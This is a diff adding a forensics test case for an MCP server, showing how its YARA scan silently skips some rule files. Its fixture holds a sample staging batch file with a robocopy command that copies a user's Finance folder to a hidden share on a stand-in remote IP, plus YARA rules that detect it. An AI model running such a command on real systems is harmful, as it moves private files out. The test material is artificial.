@@ -1,0 +1,110 @@
+# Matrix case P1018-009: compile_rules (parsers/yara_scanner.py 90-134)
+# builds the rule set from rule_paths and drops three kinds of entry without
+# saying so: a path that does not exist (neither is_file nor is_dir), a file
+# whose suffix is not exactly ".yar" or ".yara" (the test is case-sensitive,
+# so RULES.YAR copied from a Windows share is dropped), and a file whose name
+# is on EXTERNAL_VAR_FILES (rules that use external variables). Only when
+# nothing is left does it raise "No valid YARA rules found". yara_scan_file
+# (server.py 2785-2793) returns the matches with no list of the rule files
+# used or skipped.
+# Here an analyst's rule set has four entries for a staging script found in
+# jsmith's Temp folder: exfil_dest.yar (matches the destination IP),
+# STAGING_ROBOCOPY.YAR (matches the robocopy copy to the drop$ share),
+# exfil_domains.yar (named in the list but not on disk) and
+# gen_susp_obfuscation.yar (a rule that uses the `filepath` external
+# variable). The scan reports one match and nothing about the three dropped
+# entries; scanning with STAGING_ROBOCOPY.YAR alone fails with "No valid YARA
+# rules found", and yara_list_rules reports the external-variable file as
+# skipped but not the other two.
+case_id: P1018-009
+problem: P1018
+server: winforensics-mcp
+variant: winforensics-mcp-cce7f36
+commit: cce7f360873fc9ae564296017cbffe2a603d83dd
+display: multi-call
+level: mcp
+realism: common
+realism_ko: "분석가는 팀 규칙과 공유 폴더에서 받은 규칙을 섞어 경로 목록으로 넘긴다. Windows에서 만든 규칙 파일은 확장자가 대문자(.YAR)인 일이 흔하고, 목록의 경로 하나가 잘못 적히는 일도 흔하다."
+coverage: "partial: yara_scan_file; the same compile_rules runs for yara_scan_directory and hunt_ioc"
+coverage_ko: "`yara_scan_file`만 보였다. `yara_scan_directory`와 `hunt_ioc`도 같은 `compile_rules`를 쓴다."
+summary: yara_scan_file with four rule paths compiles only exfil_dest.yar and returns one match; the missing exfil_domains.yar, the STAGING_ROBOCOPY.YAR file (upper-case suffix) and the external-variable gen_susp_obfuscation.yar are dropped with no note, although STAGING_ROBOCOPY.YAR would have matched the same file.
+summary_ko: "규칙 경로 넷으로 `yara_scan_file`을 부르자 서버는 `exfil_dest.yar` 하나로만 검사해 일치 하나를 돌려주었다. 없는 경로, 확장자가 대문자인 규칙 파일, 외부 변수를 쓰는 규칙 파일은 알림 없이 빠졌다. 빠진 대문자 확장자 규칙은 같은 파일에 일치하는 규칙이었다."
+symptom_ko: "응답에는 `Exfil_Dest_198_51_100_23` 일치 하나만 있고, 어떤 규칙 파일을 썼고 어떤 것을 뺐는지가 없다. 대문자 확장자 파일만 주면 서버는 'No valid YARA rules found'로 실패해, 그 파일을 규칙으로 보지 않았음을 드러낸다. `yara_list_rules`는 외부 변수 파일만 건너뜀으로 적고 나머지 둘은 목록에서 아예 빠진다."
+expected_ko: "검사에 실제로 쓴 규칙 파일 목록과 빼낸 항목, 그 이유(없는 경로, 확장자, 외부 변수)를 검사 응답에 함께 남겨야 한다."
+impact_ko: "모델과 분석가는 넘긴 규칙 넷으로 검사했다고 보고, `Robocopy_Share_Staging` 규칙에 걸리지 않았다고 읽는다. 실제로는 그 규칙이 검사에 들어가지 않았다."
+setup_ko: "jsmith의 Temp 폴더에 공유 폴더로 문서를 복사하는 배치 파일을 두었다. 규칙은 넷을 넘겼다. 목적지 IP 규칙, 대문자 확장자 규칙 파일, 디스크에 없는 경로, 외부 변수를 쓰는 규칙 파일이다."
+fixture:
+  - path: triage/C/Users/jsmith/AppData/Local/Temp/sync.bat
+    text: "@echo off\r\nrobocopy \"C:\\Users\\jsmith\\Documents\\Finance\" \"\\\\198.51.100.23\\drop$\\jsmith\" /E /R:0 /W:0 /NP\r\n"
+  - path: rules/local/exfil_dest.yar
+    root: outside
+    text: |
+      rule Exfil_Dest_198_51_100_23
+      {
+          meta:
+              description = "Copy destination seen in case IR-117"
+          strings:
+              $ip = "198.51.100.23"
+          condition:
+              $ip
+      }
+  - path: rules/vendor/STAGING_ROBOCOPY.YAR
+    root: outside
+    text: |
+      rule Robocopy_Share_Staging
+      {
+          meta:
+              description = "robocopy of a user folder to a hidden share"
+          strings:
+              $a = "robocopy" nocase
+              $b = "drop$"
+          condition:
+              all of them
+      }
+  - path: rules/vendor/gen_susp_obfuscation.yar
+    root: outside
+    text: |
+      rule Batch_In_User_Temp
+      {
+          strings:
+              $a = "@echo off" nocase
+          condition:
+              $a and filepath contains "\\Temp"
+      }
+steps:
+  - tool: yara_scan_file
+    note_ko: "결함 호출: 규칙 경로 넷으로 배치 파일 검사"
+    args:
+      file_path: ${EVIDENCE}/triage/C/Users/jsmith/AppData/Local/Temp/sync.bat
+      rule_paths:
+        - ${OUTSIDE}/rules/local/exfil_dest.yar
+        - ${OUTSIDE}/rules/vendor/STAGING_ROBOCOPY.YAR
+        - ${OUTSIDE}/rules/local/exfil_domains.yar
+        - ${OUTSIDE}/rules/vendor/gen_susp_obfuscation.yar
+  - tool: yara_scan_file
+    note_ko: "대조: 대문자 확장자 규칙 파일만으로 같은 파일 검사"
+    args:
+      file_path: ${EVIDENCE}/triage/C/Users/jsmith/AppData/Local/Temp/sync.bat
+      rule_paths:
+        - ${OUTSIDE}/rules/vendor/STAGING_ROBOCOPY.YAR
+  - tool: yara_list_rules
+    note_ko: "대조: 같은 경로 넷의 규칙 목록"
+    args:
+      rule_paths:
+        - ${OUTSIDE}/rules/local/exfil_dest.yar
+        - ${OUTSIDE}/rules/vendor/STAGING_ROBOCOPY.YAR
+        - ${OUTSIDE}/rules/local/exfil_domains.yar
+        - ${OUTSIDE}/rules/vendor/gen_susp_obfuscation.yar
+expect:
+  - step: 1
+    note_ko: "검사는 목적지 IP 규칙 하나의 일치만 돌려준다"
+    regex: '"rule":\s*"Exfil_Dest_198_51_100_23".*"match_count":\s*1\b'
+  - step: 1
+    note_ko: "응답에 빠진 규칙 파일이나 건너뛴 이유가 없다"
+    not_regex: 'STAGING_ROBOCOPY|exfil_domains|gen_susp_obfuscation|skip'
+  - step: 2
+    note_ko: "대문자 확장자 규칙 파일만 주면 규칙이 없다고 실패한다: 첫 검사에서 이 파일이 빠졌다"
+    regex: 'No valid YARA rules found'
+  - step: 3
+    note_ko: "규칙 목록은 외부 변수 파일만 건너뜀으로 적고, 없는 경로와 대문자 확장자 파일은 목록에서도 빠진다"
+    regex: '"skip_reason":\s*"Uses external variables".*"total_files":\s*2\b'
